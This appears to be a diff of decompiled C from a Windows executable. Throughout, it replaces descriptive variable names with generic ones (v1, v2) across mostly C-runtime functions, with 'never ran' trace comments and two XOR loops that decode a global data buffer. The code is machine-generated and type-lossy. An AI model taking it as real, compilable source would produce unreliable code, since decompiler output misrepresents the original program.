 
 
@@ -4566,7 +4319,7 @@ void __cdecl sub_403258(int a1)
 {
   int v1;
   int v2;
-  int error_code;
+  int v3;
   int v4;
 
   if (a1 == 0) {
@@ -4577,8 +4330,8 @@ void __cdecl sub_403258(int a1)
     return;
   }
   v2 = sub_402f63();
-  error_code = GetLastError();
-  v4 = sub_402f21(error_code);
+  v3 = GetLastError();
+  v4 = sub_402f21(v3);
   *(int *)v2 = v4;
   return;
 }
@@ -5280,14 +5033,14 @@ __int64 __cdecl sub_406850(unsigned int a1, unsigned __int8 a2, unsigned int a3)
   unsigned int v16;
   int v17;
   int v18;
-  unsigned int count;
-  unsigned int index;
+  unsigned int v19;
+  unsigned int v20;
   int v21;
   unsigned int v22;
   int v23;
   int v24;
-  unsigned int count2;
-  unsigned int index2;
+  unsigned int v25;
+  unsigned int v26;
 
   if (a3 == 0) {
     // never ran
@@ -5394,10 +5147,10 @@ __int64 __cdecl sub_406850(unsigned int a1, unsigned __int8 a2, unsigned int a3)
     // never ran
     return CONCAT44(v14, a1);
   }
-  count = v14 >> 4;
-  for (index = 0; index < count; index++) {
+  v19 = v14 >> 4;
+  for (v20 = 0; v20 < v19; v20++) {
     // never ran
-    v21 = v17 + (int)index * 16;
+    v21 = v17 + (int)v20 * 16;
     *(__int64 *)v21 = 0;
     *(__int64 *)(v21 + 8) = 0;
   }
@@ -5406,16 +5159,16 @@ __int64 __cdecl sub_406850(unsigned int a1, unsigned __int8 a2, unsigned int a3)
     // never ran
     return CONCAT44(v22, a1);
   }
-  v23 = v17 + index * 16;
+  v23 = v17 + v20 * 16;
   for (v24 = v22 >> 2; v24 != 0; v24--) {
     // never ran
     *(int *)v23 = 0;
     v23 += 4;
   }
-  count2 = a3 & 3;
-  for (index2 = 0; index2 < count2; index2++) {
+  v25 = a3 & 3;
+  for (v26 = 0; v26 < v25; v26++) {
     // never ran
-    *(_BYTE *)(v23 + index2) = 0;
+    *(_BYTE *)(v23 + v26) = 0;
   }
   return CONCAT44((unsigned int)v24, a1);
 }
@@ -6024,7 +5777,7 @@ int __cdecl sub_4073fe(void)
   int v4;
   int v5;
   int v6;
-  int length;
+  int v7;
 
   v1 = GetEnvironmentStringsW();
   if (v1 == 0) {
@@ -6050,8 +5803,8 @@ int __cdecl sub_4073fe(void)
   if (v5 != 0) {
     v6 = sub_408789(v5);
     if (v6 != 0) {
-      length = WideCharToMultiByte(0, 0, v1, v4, v6, v5, 0, 0);
-      if (length == 0) {
+      v7 = WideCharToMultiByte(0, 0, v1, v4, v6, v5, 0, 0);
+      if (v7 == 0) {
         // never ran
         sub_403258(v6);
         v6 = 0;
@@ -6083,10 +5836,10 @@ int __cdecl sub_407495(void)
   int v5;
   unsigned int v6;
   unsigned int v7;
-  int index;
+  int v8;
   int v9;
   unsigned __int8 v10;
-  int file_type;
+  int v11;
   int v12;
   int v13;
   int v14;
@@ -6096,7 +5849,7 @@ int __cdecl sub_407495(void)
   int v18;
   int v19;
   int v20;
-  int file_type2;
+  int v21;
   int v22;
   int v23;
   int v24;
@@ -6166,18 +5919,18 @@ int __cdecl sub_407495(void)
         v5 += 4;
       }
 LABEL_4075b0:
-      for (index = 0; index < v4; index++) {
+      for (v8 = 0; v8 < v4; v8++) {
         v9 = *(int *)frame.f_44;
         if (v9 != -1 && v9 != -2) {
           v10 = *(_BYTE *)frame.f_48;
           if ((unsigned __int8)(v10 & 1) != 0) {
             if ((unsigned __int8)(v10 & 8) == 0) {
-              file_type = GetFileType(v9);
-              if (file_type == 0) {
+              v11 = GetFileType(v9);
+              if (v11 == 0) {
                 goto LABEL_40761c;
               }
             }
-            v12 = ((index & 0x1f) << 6) + *(int *)((index >> 5) * 4 + (int)&dword_51a200);
+            v12 = ((v8 & 0x1f) << 6) + *(int *)((v8 >> 5) * 4 + (int)&dword_51a200);
             *(int *)v12 = *(int *)frame.f_44;
             *(_BYTE *)(v12 + 4) = *(_BYTE *)frame.f_48;
             v13 = InitializeCriticalSectionAndSpinCount(v12 + 12, 4000);
@@ -6214,11 +5967,11 @@ LABEL_40761c:
       }
       v20 = GetStdHandle(v19);
       if (v20 != -1 && v20 != 0) {
-        file_type2 = GetFileType(v20);
-        if (file_type2 != 0) {
+        v21 = GetFileType(v20);
+        if (v21 != 0) {
           *(int *)v17 = v20;
-          if ((unsigned __int8)file_type2 != 2) {
-            if ((unsigned __int8)file_type2 == 3) {
+          if ((unsigned __int8)v21 != 2) {
+            if ((unsigned __int8)v21 == 3) {
               v22 = v17 + 4;
               *(_BYTE *)v22 |= 8;
             }
@@ -6330,7 +6083,7 @@ int __cdecl sub_40785d(void)
   int v5;
   int v6;
   int v7;
-  int thread_id;
+  int v8;
 
   v1 = GetLastError();
   v2 = dword_412568;
@@ -6349,9 +6102,9 @@ int __cdecl sub_40785d(void)
       }
       else {
         sub_4077a9(v4, 0);
-        thread_id = GetCurrentThreadId();
+        v8 = GetCurrentThreadId();
         *(int *)(v4 + 4) = -1;
-        *(int *)v4 = thread_id;
+        *(int *)v4 = v8;
       }
     }
   }
@@ -6375,11 +6128,11 @@ int __cdecl sub_4078d6(void)
 
 int __cdecl sub_407a1f(void)
 {
-  int module;
-  int procedure_address;
-  int procedure_address2;
-  int procedure_address3;
-  int procedure_address4;
+  int v1;
+  int v2;
+  int v3;
+  int v4;
+  int v5;
   int v6;
   int v7;
   int v8;
@@ -6394,20 +6147,20 @@ int __cdecl sub_407a1f(void)
   int v17;
   int v18;
   int v19;
-  int thread_id;
+  int v20;
 
-  module = GetModuleHandleW(&byte_40ee00);
-  if (module != 0) {
-    procedure_address = GetProcAddress(module,"FlsAlloc");
-    dword_519fe0 = procedure_address;
-    procedure_address2 = GetProcAddress(module,"FlsGetValue");
-    dword_519fe4 = procedure_address2;
-    procedure_address3 = GetProcAddress(module,"FlsSetValue");
-    dword_519fe8 = procedure_address3;
-    procedure_address4 = GetProcAddress(module,"FlsFree");
+  v1 = GetModuleHandleW(&byte_40ee00);
+  if (v1 != 0) {
+    v2 = GetProcAddress(v1,"FlsAlloc");
+    dword_519fe0 = v2;
+    v3 = GetProcAddress(v1,"FlsGetValue");
+    dword_519fe4 = v3;
+    v4 = GetProcAddress(v1,"FlsSetValue");
+    dword_519fe8 = v4;
+    v5 = GetProcAddress(v1,"FlsFree");
     v6 = dword_40e0bc;
-    dword_519fec = procedure_address4;
-    if (dword_519fe0 == 0 || (dword_519fe4 == 0 || (dword_519fe8 == 0 || procedure_address4 == 0))) {
+    dword_519fec = v5;
+    if (dword_519fe0 == 0 || (dword_519fe4 == 0 || (dword_519fe8 == 0 || v5 == 0))) {
       // never ran
       dword_519fe4 = dword_40e0b8;
       dword_519fe0 = (int)sub_40772f;
@@ -6441,9 +6194,9 @@ int __cdecl sub_407a1f(void)
               v19 = (int)(*(unsigned __int64 (__fastcall *)(int, int, int, int))v18)(0, 0, v17, v16);
               if (v19 != 0) {
                 sub_4077a9(v16, 0);
-                thread_id = GetCurrentThreadId();
+                v20 = GetCurrentThreadId();
                 *(int *)(v16 + 4) = -1;
-                *(int *)v16 = thread_id;
+                *(int *)v16 = v20;
                 return 1;
               }
             }
@@ -6464,8 +6217,8 @@ int __cdecl sub_407b9a(void)
   unsigned int v1;
   unsigned int v2;
   unsigned int v3;
-  unsigned int process_id;
-  unsigned int thread_id;
+  unsigned int v4;
+  unsigned int v5;
   unsigned int v6;
   unsigned int v7;
   unsigned int v8;
@@ -6481,10 +6234,10 @@ int __cdecl sub_407b9a(void)
     GetSystemTimeAsFileTime(var_C_2);
     v2 = (unsigned int)var_C_2[1];
     v3 = (unsigned int)var_C_2[0];
-    process_id = GetCurrentProcessId();
-    thread_id = GetCurrentThreadId();
+    v4 = GetCurrentProcessId();
+    v5 = GetCurrentThreadId();
     v6 = GetTickCount();
-    v7 = v2 ^ v3 ^ process_id ^ thread_id ^ v6;
+    v7 = v2 ^ v3 ^ v4 ^ v5 ^ v6;
     QueryPerformanceCounter(var_14);
     v8 = (unsigned int)var_14[1] ^ (unsigned int)var_14[0];
     v9 = v7 ^ v8;
@@ -6821,16 +6574,16 @@ int __cdecl sub_40905e(int a1, int a2, int a3)
 int __cdecl sub_4092d4(int a1)
 {
   int v1;
-  unsigned int index;
+  unsigned int v2;
   int v3;
   int v4;
   unsigned __int8 v5;
   int v6;
-  unsigned int index2;
+  unsigned int v7;
   unsigned __int8 v8;
   int v9;
   unsigned __int8 v10;
-  unsigned int index3;
+  unsigned int v11;
   unsigned __int16 v12;
   int v13;
   unsigned __int8 v14;
@@ -6840,31 +6593,31 @@ int __cdecl sub_4092d4(int a1)
 
   v1 = GetCPInfo(*(int *)(a1 + 4), var_51C);
   if (v1 == 0) {
-    for (index = 0; index < 256; index++) {
+    for (v2 = 0; v2 < 256; v2++) {
       // never ran
-      v3 = a1 + (int)index + 285;
-      if (index < 65 || index > 90) {
-        if (index < 97 || index > 122) {
+      v3 = a1 + (int)v2 + 285;
+      if (v2 < 65 || v2 > 90) {
+        if (v2 < 97 || v2 > 122) {
           *(_BYTE *)v3 = 0;
           goto LABEL_409451;
         }
-        v4 = a1 + (int)index + 29;
+        v4 = a1 + (int)v2 + 29;
         *(_BYTE *)v4 |= 32;
-        v5 = (unsigned __int8)(index - 32);
+        v5 = (unsigned __int8)(v2 - 32);
       }
       else {
-        v6 = a1 + (int)index + 29;
+        v6 = a1 + (int)v2 + 29;
         *(_BYTE *)v6 |= 16;
-        v5 = (unsigned __int8)(index + 32);
+        v5 = (unsigned __int8)(v2 + 32);
       }
       *(_BYTE *)v3 = v5;
 LABEL_409451:
       ;
     }
-    return a1 + index + 284;
+    return a1 + v2 + 284;
   }
-  for (index2 = 0; index2 < 256; index2++) {
-    *(_BYTE *)((int)var_515 + index2 + 1037) = (unsigned __int8)index2;
+  for (v7 = 0; v7 < 256; v7++) {
+    *(_BYTE *)((int)var_515 + v7 + 1037) = (unsigned __int8)v7;
   }
   v8 = var_51C[6];
   *(_BYTE *)((int)var_515 + 0x40d) = ' ';
@@ -6881,27 +6634,27 @@ LABEL_409451:
   sub_40c5f1(0, 1,(int)var_515 + 0x40d, 256,(int)var_515 + 0xd,*(int *)(a1 + 4),*(int *)(a1 + 12), 0);
   sub_40c4c4(0,*(int *)(a1 + 12), 256,(int)var_515 + 0x40d, 256,(int)var_515 + 0x30d, 256,*(int *)(a1 + 4), 0);
   sub_40c4c4(0,*(int *)(a1 + 12), 512,(int)var_515 + 0x40d, 256,(int)var_515 + 0x20d, 256,*(int *)(a1 + 4), 0);
-  for (index3 = 0; index3 < 256; index3++) {
-    v12 = *(_WORD *)((int)var_515 + index3 * 2 + 13);
+  for (v11 = 0; v11 < 256; v11++) {
+    v12 = *(_WORD *)((int)var_515 + v11 * 2 + 13);
     if ((unsigned __int16)(v12 & 1) == 0) {
       if ((unsigned __int16)(v12 & 2) == 0) {
-        *(_BYTE *)(a1 + index3 + 285) = 0;
+        *(_BYTE *)(a1 + v11 + 285) = 0;
         goto LABEL_4093fd;
       }
-      v13 = a1 + (int)index3 + 29;
+      v13 = a1 + (int)v11 + 29;
       *(_BYTE *)v13 |= 32;
-      v14 = *(_BYTE *)((int)var_515 + index3 + 525);
+      v14 = *(_BYTE *)((int)var_515 + v11 + 525);
     }
     else {
-      v15 = a1 + (int)index3 + 29;
+      v15 = a1 + (int)v11 + 29;
       *(_BYTE *)v15 |= 16;
-      v14 = *(_BYTE *)((int)var_515 + index3 + 781);
+      v14 = *(_BYTE *)((int)var_515 + v11 + 781);
     }
-    *(_BYTE *)(a1 + index3 + 285) = v14;
+    *(_BYTE *)(a1 + v11 + 285) = v14;
 LABEL_4093fd:
     ;
   }
-  return index3;
+  return v11;
 }
 
 
@@ -6958,7 +6711,7 @@ int __cdecl sub_409508(int a1)
     unsigned __int8 f_c;
   } LocalFrame;
   int v1;
-  int code_page;
+  int v2;
   int v3;
   LocalFrame frame;
 
@@ -6973,25 +6726,25 @@ int __cdecl sub_409508(int a1)
         }
         return a1;
       }
-      code_page = *(int *)(frame.f_0 + 4);
+      v2 = *(int *)(frame.f_0 + 4);
       dword_51a178 = 1;
     }
     else {
       dword_51a178 = 1;
-      code_page = GetACP();
+      v2 = GetACP();
     }
   }
   else {
     // never ran
     dword_51a178 = 1;
-    code_page = GetOEMCP();
+    v2 = GetOEMCP();
   }
   if (frame.f_c == 0) {
-    return code_page;
+    return v2;
   }
   v3 = frame.f_8 + 112;
   *(int *)v3 &= 0xfffffffdU;
-  return code_page;
+  return v2;
 }
 
 
@@ -7419,7 +7172,7 @@ int __cdecl sub_40c2dd(int a1, int a2, unsigned int a3, int a4, int a5, int a6, 
   unsigned int v9;
   int v10;
   unsigned int v11;
-  int length;
+  int v12;
   int v13;
   __int64 v14;
   unsigned int v15;
@@ -7499,8 +7252,8 @@ LABEL_40c3a8:
       *(int *)(v11 - 16) = a4;
       *(int *)(v11 - 20) = 1;
       *(_DWORD *)(v11 - 24) = a8;
-      length = MultiByteToWideChar(a8, 1, a4, a5, v10, v6);
-      if (length == 0) {
+      v12 = MultiByteToWideChar(a8, 1, a4, a5, v10, v6);
+      if (v12 == 0) {
         v13 = 0;
       }
       else {
@@ -7909,18 +7662,12 @@ int __cdecl sub_406f75(void)
 int __cdecl sub_4017a0(void)
 {
   typedef struct {
-    int f_0;
-    int f_4;
-    int f_8;
-    int f_c;
-    unsigned __int16 f_10;
-    unsigned __int8 f_12;
-    unsigned __int8 unknown_13[1];
+    unsigned __int8 unknown_0[20];
   } LocalFrame;
   int v1;
   int v2;
   int v3;
-  unsigned int count;
+  unsigned int v4;
   unsigned int v5;
   unsigned int v6;
   int v7;
@@ -7944,9 +7691,9 @@ int __cdecl sub_4017a0(void)
     // never ran
     v3++;
   }
-  count = dword_519438;
+  v4 = dword_519438;
   v5 = (unsigned int)v3 - (unsigned int)v2;
-  for (v6 = 0; v6 < count; v6++) {
+  for (v6 = 0; v6 < v4; v6++) {
     // never ran
     v7 = (int)(v6 % v5) + v2;
     *(_BYTE *)(v6 + (int)&byte_4131f8) ^= *(_BYTE *)v7;
@@ -7966,7 +7713,7 @@ int __cdecl sub_4018a0(void)
   int v7;
   int v8;
   int v9;
-  unsigned int count;
+  unsigned int v10;
   unsigned int v11;
   unsigned int v12;
   int var_1084;
@@ -8035,9 +7782,9 @@ int __cdecl sub_4018a0(void)
     sub_401e30(v8, v7 + 11, 7);
     for (v9 = v8; *(_BYTE *)v9 != 0; v9++) {
     }
-    count = dword_519438;
+    v10 = dword_519438;
     v11 = (unsigned int)v9 - (unsigned int)v8;
-    for (v12 = 0; v12 < count; v12++) {
+    for (v12 = 0; v12 < v10; v12++) {
       *(_BYTE *)(v12 + (int)&byte_4131f8) ^= *(_BYTE *)(v12 % v11 + v8);
     }
   }
@@ -8183,8 +7930,7 @@ LABEL_401cfe:
 int __cdecl sub_401d46(int a1, unsigned int a2)
 {
   typedef struct {
-    unsigned __int8 unknown_0[20];
-    int f_14;
+    unsigned __int8 unknown_0[24];
     int f_18;
     int f_1c;
     int f_20;
@@ -8677,20 +8423,20 @@ void __cdecl sub_402770(int a1)
 
 int __cdecl sub_402a0a(int a1)
 {
-  int module;
-  int procedure_address;
+  int v1;
+  int v2;
 
-  module = GetModuleHandleW(&byte_40e204);
-  if (module == 0) {
+  v1 = GetModuleHandleW(&byte_40e204);
+  if (v1 == 0) {
     // never ran
-    return module;
+    return v1;
   }
-  procedure_address = GetProcAddress(module,"CorExitProcess");
-  if (procedure_address == 0) {
+  v2 = GetProcAddress(v1,"CorExitProcess");
+  if (v2 == 0) {
     // never ran
-    return procedure_address;
+    return v2;
   }
-  return (int)(*(unsigned __int64 (__fastcall *)(int, int, int))procedure_address)(0, 0, a1);
+  return (int)(*(unsigned __int64 (__fastcall *)(int, int, int))v2)(0, 0, a1);
 }
 
 
@@ -8774,7 +8520,7 @@ int __cdecl sub_402d1b(int a1)
   int v4;
   int v5;
   int v6;
-  int length;
+  int v7;
   int v8;
   unsigned int v9;
   int v10;
@@ -8787,7 +8533,7 @@ int __cdecl sub_402d1b(int a1)
   int v17;
   int v18;
   int v19;
-  unsigned int index;
+  unsigned int v20;
   int v21;
   int v22;
   LocalFrame frame;
@@ -8829,8 +8575,8 @@ int __cdecl sub_402d1b(int a1)
       frame.f_30c = (int)&byte_51980a;
       frame.f_308 = 0;
       word_519a12 = 0;
-      length = GetModuleFileNameW(0,&byte_51980a, 260);
-      if (length != 0) {
+      v7 = GetModuleFileNameW(0,&byte_51980a, 260);
+      if (v7 != 0) {
         v5 = (int)&frame + 0x314;
         a1 = (int)&byte_51980a;
         v6 = 763;
@@ -8909,10 +8655,10 @@ LABEL_402de5:
     // never ran
     return v19;
   }
-  for (index = 0; index < 500; index++) {
+  for (v20 = 0; v20 < 500; v20++) {
     // never ran
-    v21 = v1 + (int)index * 2;
-    var_1FC[index] = *(_BYTE *)v21;
+    v21 = v1 + (int)v20 * 2;
+    var_1FC[v20] = *(_BYTE *)v21;
     if (*(_WORD *)v21 == 0) {
       break;
     }
@@ -9097,11 +8843,11 @@ int __cdecl sub_403000(unsigned int a1, unsigned __int8 a2)
 
 int __cdecl sub_4031f6(void)
 {
-  int process;
+  int v1;
 
   sub_4030cd();
-  process = GetCurrentProcess();
-  return TerminateProcess(process,-0x3ffffbe9);
+  v1 = GetCurrentProcess();
+  return TerminateProcess(v1,-0x3ffffbe9);
 }
 
 
@@ -9155,19 +8901,19 @@ int __cdecl sub_4034fe(int a1, int a2, int a3, int a4)
 
 int __cdecl sub_403759(int a1, unsigned int a2)
 {
-  unsigned int file_attributes;
+  unsigned int v1;
   int v2;
   int v3;
-  int error_code;
+  int v4;
   int v5;
   int v6;
   int v7;
 
   if (a1 != 0 && (a2 & 0xfffffff9U) == 0) {
     // never ran
-    file_attributes = GetFileAttributesA(a1);
-    if (file_attributes != -1) {
-      if ((file_attributes & 0x10) != 0 || ((file_attributes & 1) == 0 || (a2 & 2) == 0)) {
+    v1 = GetFileAttributesA(a1);
+    if (v1 != -1) {
+      if ((v1 & 0x10) != 0 || ((v1 & 1) == 0 || (a2 & 2) == 0)) {
         return 0;
       }
       v2 = sub_402f76();
@@ -9176,8 +8922,8 @@ int __cdecl sub_403759(int a1, unsigned int a2)
       *(int *)v3 = 13;
     }
     else {
-      error_code = GetLastError();
-      sub_402f89(error_code);
+      v4 = GetLastError();
+      sub_402f89(v4);
     }
     v5 = sub_402f63();
     return *(int *)v5;
@@ -9480,7 +9226,7 @@ LABEL_404ccd:
 
 int __cdecl sub_404d26(void)
 {
-  int index;
+  int v1;
   int v2;
   int v3;
   int v4;
@@ -9494,26 +9240,26 @@ int __cdecl sub_404d26(void)
 
   // right only while nothing it calls raises an exception: what it does then is not written
   sub_407db7(1);
-  for (index = 0; dword_51b320 > index; index++) {
+  for (v1 = 0; dword_51b320 > v1; v1++) {
     // never ran
-    v2 = dword_51a304 + index * 4;
+    v2 = dword_51a304 + v1 * 4;
     if (*(int *)v2 == 0) {
       v3 = sub_408789(56);
-      *(int *)(dword_51a304 + index * 4) = v3;
+      *(int *)(dword_51a304 + v1 * 4) = v3;
       if (v3 == 0) {
         v4 = 0;
         goto LABEL_404e1f;
       }
-      v5 = InitializeCriticalSectionAndSpinCount(*(int *)(dword_51a304 + index * 4) + 32, 4000);
+      v5 = InitializeCriticalSectionAndSpinCount(*(int *)(dword_51a304 + v1 * 4) + 32, 4000);
       v6 = dword_51a304;
       if (v5 != 0) {
-        v7 = index * 4;
+        v7 = v1 * 4;
         EnterCriticalSection(*(int *)(v6 + v7) + 32);
         v4 = *(int *)(dword_51a304 + v7);
         *(int *)(v4 + 12) = 0;
         goto LABEL_404e1f;
       }
-      v8 = index * 4;
+      v8 = v1 * 4;
       sub_403258(*(int *)(v6 + v8));
       *(int *)(dword_51a304 + v8) = 0;
       v4 = 0;
@@ -9521,20 +9267,20 @@ int __cdecl sub_404d26(void)
     }
     v9 = *(_DWORD *)(*(int *)v2 + 12);
     if ((unsigned __int8)(v9 & 0x83) == 0 && (v9 & 0x8000) == 0) {
-      if (index >= 3 && index <= 19) {
-        v10 = sub_407cf5(index + 16);
+      if (v1 >= 3 && v1 <= 19) {
+        v10 = sub_407cf5(v1 + 16);
         if (v10 == 0) {
           v4 = 0;
           goto LABEL_404e1f;
         }
       }
-      v11 = index * 4;
-      sub_403a4e(index,*(int *)(dword_51a304 + v11));
+      v11 = v1 * 4;
+      sub_403a4e(v1,*(int *)(dword_51a304 + v11));
       v4 = *(int *)(dword_51a304 + v11);
       if ((unsigned __int8)(*(_BYTE *)(v4 + 12) & 0x83) == 0) {
         goto LABEL_404e1f;
       }
-      sub_403abc(index, v4);
+      sub_403abc(v1, v4);
     }
   }
   v4 = 0;
@@ -9728,7 +9474,7 @@ int __cdecl sub_405116(unsigned int a1, unsigned int a2, unsigned int a3)
   int v9;
   int v10;
   int v11;
-  int code_page;
+  int v12;
   int v13;
   unsigned __int8 v14;
   unsigned __int16 v15;
@@ -9760,13 +9506,13 @@ int __cdecl sub_405116(unsigned int a1, unsigned int a2, unsigned int a3)
   int v41;
   unsigned __int16 v42;
   int v43;
-  int length;
+  int v44;
   int v45;
   int v46;
   int v47;
   int v48;
   int v49;
-  int error_code;
+  int v50;
   unsigned int v51;
   unsigned int v52;
   unsigned int v53;
@@ -9779,13 +9525,13 @@ int __cdecl sub_405116(unsigned int a1, unsigned int a2, unsigned int a3)
   unsigned int v60;
   unsigned int v61;
   int v62;
-  unsigned int index;
+  unsigned int v63;
   unsigned __int8 v64;
   int v65;
   int v66;
   int v67;
   int v68;
-  int error_code2;
+  int v69;
   int v70;
   int v71;
   int v72;
@@ -9835,9 +9581,9 @@ int __cdecl sub_405116(unsigned int a1, unsigned int a2, unsigned int a3)
         *(int *)((int)var_1B14 + 0x18) = v10;
         v11 = GetConsoleMode(v10,(int)var_1B14 + 0x30);
         if (v11 != 0 && (v9 != 0 || *(_BYTE *)((int)var_1B14 + 0x4f) != 0)) {
-          code_page = GetConsoleCP();
+          v12 = GetConsoleCP();
           v13 = *(int *)((int)var_1B14 + 0x44);
-          *(int *)((int)var_1B14 + 0x30) = code_page;
+          *(int *)((int)var_1B14 + 0x30) = v12;
           *(int *)((int)var_1B14 + 0x3c) = 0;
           *(int *)((int)var_1B14 + 0x50) = 0;
           while (true) {
@@ -10021,14 +9767,14 @@ LABEL_4056a9:
               *(int *)((int)var_1B14 + 8) = (int)var_1B14 + 0x1458;
               *(int *)((int)var_1B14 + 4) = 0;
               *(int *)var_1B14 = 65001;
-              length = WideCharToMultiByte(65001, 0,(int)var_1B14 + 0x1458, v43,(int)var_1B14 + 0x700, 3413, 0, 0);
-              if (length == 0) {
+              v44 = WideCharToMultiByte(65001, 0,(int)var_1B14 + 0x1458, v43,(int)var_1B14 + 0x700, 3413, 0, 0);
+              if (v44 == 0) {
                 break;
               }
               v45 = 0;
               while (true) {
                 *(__int64 *)((int)var_1B14 + 0x18) = (unsigned __int64)((unsigned int)var_1B14 + 0x38);
-                v46 = length - v45;
+                v46 = v44 - v45;
                 *(int *)((int)var_1B14 + 0x14) = v46;
                 v47 = (int)var_1B14 + v45 + 1792;
                 *(int *)((int)var_1B14 + 0x10) = v47;
@@ -10039,14 +9785,14 @@ LABEL_4056a9:
                   break;
                 }
                 v45 += *(int *)((int)var_1B14 + 0x38);
-                if (v45 >= length) {
+                if (v45 >= v44) {
                   goto LABEL_405723;
                 }
               }
-              error_code = GetLastError();
-              *(int *)((int)var_1B14 + 0x54) = error_code;
+              v50 = GetLastError();
+              *(int *)((int)var_1B14 + 0x54) = v50;
 LABEL_405723:
-              if (v45 < length) {
+              if (v45 < v44) {
                 goto LABEL_405783;
               }
               v51 = *(_DWORD *)((int)var_1B14 + 0x3c) - *(_DWORD *)((int)var_1B14 + 0x44);
@@ -10110,7 +9856,7 @@ LABEL_4055da:
           while (true) {
             v61 = v60 - *(int *)((int)var_1B14 + 0x44);
             v62 = (int)var_1B14 + 0x58;
-            for (index = 0; index < 0x13ff && v61 < a3; index++) {
+            for (v63 = 0; v63 < 0x13ff && v61 < a3; v63++) {
               v64 = *(_BYTE *)v60;
               v60++;
               *(_DWORD *)((int)var_1B14 + 0x30) = v60;
@@ -10118,7 +9864,7 @@ LABEL_4055da:
                 (*(int *)((int)var_1B14 + 0x40))++;
                 *(_BYTE *)v62 = 13;
                 v62++;
-                index++;
+                v63++;
               }
               *(_BYTE *)v62 = v64;
               v61++;
@@ -10146,8 +9892,8 @@ LABEL_4055da:
         }
       }
 LABEL_405777:
-      error_code2 = GetLastError();
-      *(int *)((int)var_1B14 + 0x54) = error_code2;
+      v69 = GetLastError();
+      *(int *)((int)var_1B14 + 0x54) = v69;
 LABEL_405783:
       v70 = *(int *)((int)var_1B14 + 0x48);
       if (v70 != 0) {
@@ -10397,7 +10143,7 @@ int __cdecl sub_406a69(int a1)
   int v4;
   int v5;
   int v6;
-  int error_code;
+  int v7;
 
   v1 = sub_40b002(a1);
   if (v1 != -1) {
@@ -10413,20 +10159,20 @@ int __cdecl sub_406a69(int a1)
     v5 = sub_40b002(a1);
     v6 = CloseHandle(v5);
     if (v6 == 0) {
-      error_code = GetLastError();
+      v7 = GetLastError();
       goto LABEL_406ad1;
     }
   }
 LABEL_406acf:
-  error_code = 0;
+  v7 = 0;
 LABEL_406ad1:
   sub_40af7c(a1);
   *(_BYTE *)(*(int *)((a1 >> 5) * 4 + (int)&dword_51a200) + ((a1 & 0x1f) << 6) + 4) = 0;
-  if (error_code == 0) {
+  if (v7 == 0) {
     // never ran
     return 0;
   }
-  sub_402f89(error_code);
+  sub_402f89(v7);
   return -1;
 }
 
@@ -10682,26 +10428,26 @@ __int64 __cdecl sub_4080c0(int a1, unsigned int a2)
   int v1;
   int v2;
   unsigned __int16 v3;
-  unsigned int count;
+  unsigned int v4;
   int v5;
-  unsigned int index;
+  unsigned int v6;
   int v7;
   unsigned int v8;
 
   v1 = *(int *)(a1 + 60);
   v2 = v1 + a1;
   v3 = *(_WORD *)(v2 + 20);
-  count = *(_WORD *)(v2 + 6);
+  v4 = *(_WORD *)(v2 + 6);
   v5 = v3 + v1 + a1;
-  for (index = 0; index < count; index++) {
+  for (v6 = 0; v6 < v4; v6++) {
     // never ran
-    v7 = v5 + (int)index * 40;
+    v7 = v5 + (int)v6 * 40;
     v8 = *(_DWORD *)(v7 + 36);
     if (a2 >= v8 && *(_DWORD *)(v7 + 32) + v8 > a2) {
-      return CONCAT44(index,(unsigned int)v7 + 24);
+      return CONCAT44(v6,(unsigned int)v7 + 24);
     }
   }
-  return CONCAT44(index, 0);
+  return CONCAT44(v6, 0);
 }
 
 
@@ -11348,7 +11094,7 @@ int __cdecl sub_408981(int a1, int a2, int a3, unsigned int a4)
   int v21;
   int v22;
   int v23;
-  int error_code;
+  int v24;
   int v25;
   int v26;
   int v27;
@@ -11479,7 +11225,7 @@ LABEL_4089af:
       *(__int64 *)((int)&frame + 4) = (unsigned int)frame3.f_4;
       frame.f_0 = a2;
       v23 = CreateProcessA(a2, frame.f_4, frame.f_8, 0, 1, v22, frame.f_18, frame.f_1c,&frame2, var_28);
-      error_code = GetLastError();
+      v24 = GetLastError();
       v25 = frame2.f_34;
       frame.f_24 = v25;
       sub_403258(v25);
@@ -11519,8 +11265,8 @@ LABEL_408b69:
         CloseHandle(v30);
         return v6;
       }
-      frame.f_24 = error_code;
-      sub_402f89(error_code);
+      frame.f_24 = v24;
+      sub_402f89(v24);
       v6 = -1;
       return v6;
     }
@@ -11783,20 +11529,20 @@ int __cdecl sub_409eb5(int a1, int a2, int a3, unsigned int a4, int a5, unsigned
   int v8;
   int v9;
   int v10;
-  int file_handle;
+  int v11;
   unsigned int v12;
   int v13;
   int v14;
   int v15;
-  int file_handle2;
+  int v16;
   int v17;
   int v18;
-  int error_code;
+  int v19;
   int v20;
-  int file_type;
+  int v21;
   int v22;
   int v23;
-  int error_code2;
+  int v24;
   int v25;
   int v26;
   int v27;
@@ -11859,9 +11605,9 @@ int __cdecl sub_409eb5(int a1, int a2, int a3, unsigned int a4, int a5, unsigned
   int v84;
   int v85;
   int v86;
-  int file_handle3;
+  int v87;
   int v88;
-  int error_code3;
+  int v89;
   int v90;
   int v91;
   int v92;
@@ -12031,9 +11777,9 @@ LABEL_40a049:
     v10 = *(int *)((int)var_5C + 0x4c);
     *(int *)((int)var_5C + 4) = v10;
     *(int *)var_5C = a3;
-    file_handle = CreateFileA(a3, v10, v9,(int)var_5C + 0x28, v8,*(int *)((int)var_5C + 0x14),*(int *)((int)var_5C + 0x18));
-    *(int *)((int)var_5C + 0x38) = file_handle;
-    if (file_handle == -1) {
+    v11 = CreateFileA(a3, v10, v9,(int)var_5C + 0x28, v8,*(int *)((int)var_5C + 0x14),*(int *)((int)var_5C + 0x18));
+    *(int *)((int)var_5C + 0x38) = v11;
+    if (v11 == -1) {
       v12 = *(_DWORD *)((int)var_5C + 0x4c);
       if ((v12 & 0xc0000000U) == -0x40000000 && (a4 & 1) != 0) {
         v13 = (int)v12 & 0x7fffffff;
@@ -12046,43 +11792,43 @@ LABEL_40a049:
         *(int *)((int)var_5C + 8) = v15;
         *(int *)((int)var_5C + 4) = v13;
         *(int *)var_5C = a3;
-        file_handle2 = CreateFileA(a3, v13, v15,(int)var_5C + 0x28, v14,*(int *)((int)var_5C + 0x14),*(int *)((int)var_5C + 0x18));
-        *(int *)((int)var_5C + 0x38) = file_handle2;
-        if (file_handle2 != -1) {
+        v16 = CreateFileA(a3, v13, v15,(int)var_5C + 0x28, v14,*(int *)((int)var_5C + 0x14),*(int *)((int)var_5C + 0x18));
+        *(int *)((int)var_5C + 0x38) = v16;
+        if (v16 != -1) {
           goto LABEL_40a171;
         }
       }
       v17 = *(int *)a1;
